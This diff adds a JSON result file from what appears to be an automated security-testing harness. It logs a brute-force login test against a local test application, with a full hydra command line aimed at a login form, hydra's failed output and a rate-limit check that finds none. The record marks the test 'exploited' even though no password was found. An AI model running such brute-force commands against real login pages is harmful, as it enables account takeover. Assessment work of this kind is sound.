@@ -1,0 +1,53 @@
+{
+  "id": "T11",
+  "name": "Brute force login",
+  "category": "OWASP A07:2025 (Authentication Failures)",
+  "stride": [
+    "S"
+  ],
+  "variant": "baseline",
+  "target_url": "http://app:3000",
+  "started_at": "2026-05-27T23:12:17.818379",
+  "ended_at": "2026-05-27T23:12:18.525510",
+  "duration_seconds": 0.7071342468261719,
+  "exploited": true,
+  "severity": "high",
+  "evidence": {
+    "hydra": {
+      "tool": "hydra",
+      "password_found": false,
+      "hydra_output": " *** ignore laws and ethics anyway).\n\nHydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-05-27 23:12:18\n[DATA] max 4 tasks per 1 server, overall 4 tasks, 200 login tries (l:1/p:200), ~50 tries per task\n[DATA] attacking http-post-form://[app:3000]:80/api/login:email=jan@nextmarket.test&password=^PASS^:F=401\n0 of 1 target completed, 0 valid password found\nHydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-27 23:12:18\n[ERROR] could not resolve address: app:3000\n"
+    },
+    "rate_limit": {
+      "attempts": 200,
+      "duration_seconds": 0.17,
+      "throughput_per_second": 1161.72,
+      "status_distribution": {
+        "200": 0,
+        "302": 0,
+        "401": 200,
+        "429": 0,
+        "other": 0
+      },
+      "blocked_429": 0,
+      "block_rate_percent": 0.0,
+      "average_response_ms": 7.6,
+      "no_rate_limit": true
+    }
+  },
+  "steps_taken": [
+    "=== Hydra brute-force ===",
+    "Running: hydra -l jan@nextmarket.test -P /tmp/hydra-wordlist.txt app:3000 http-post-form /api/login:email=jan@nextmarket.test&password=^PASS^:F=401 -t 4 -f -I -o /tmp/hydra-out.txt",
+    "Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).\n\nHydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-05-27 23:12:18\n[DATA] max 4 tasks per 1 server, overall 4 tasks, 200 login tries (l:1/p:200), ~50 tries per task\n[DATA] attacking http-post-form://[app:3000]:80/api/login:email=jan@nextmarket.test&password=^PASS^:F=401\n0 of 1 target completed, 0 valid password found\nHydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-27 23:12:18\n[ERROR] could not resolve address: app:3000\n",
+    "🟢 Hydra: wszystkie próby odrzucone",
+    "\n=== Rate limiting check (Python) ===",
+    "\nWykonano 200 prób w 0.2s",
+    "Rozkład: {'200': 0, '302': 0, '401': 200, '429': 0, 'other': 0}",
+    "Zablokowanych (429): 0 (0.0%)",
+    "Brak rate limitu: True"
+  ],
+  "manual_commands": [],
+  "raw_output": "=== Hydra brute-force ===\nRunning: hydra -l jan@nextmarket.test -P /tmp/hydra-wordlist.txt app:3000 http-post-form /api/login:email=jan@nextmarket.test&password=^PASS^:F=401 -t 4 -f -I -o /tmp/hydra-out.txt\nHydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).\n\nHydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-05-27 23:12:18\n[DATA] max 4 tasks per 1 server, overall 4 tasks, 200 login tries (l:1/p:200), ~50 tries per task\n[DATA] attacking http-post-form://[app:3000]:80/api/login:email=jan@nextmarket.test&password=^PASS^:F=401\n0 of 1 target completed, 0 valid password found\nHydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-05-27 23:12:18\n[ERROR] could not resolve address: app:3000\n\n🟢 Hydra: wszystkie próby odrzucone\n\n=== Rate limiting check (Python) ===\n\nWykonano 200 prób w 0.2s\nRozkład: {'200': 0, '302': 0, '401': 200, '429': 0, 'other': 0}\nZablokowanych (429): 0 (0.0%)\nBrak rate limitu: True",
+  "error": null,
+  "extra": {}
+}
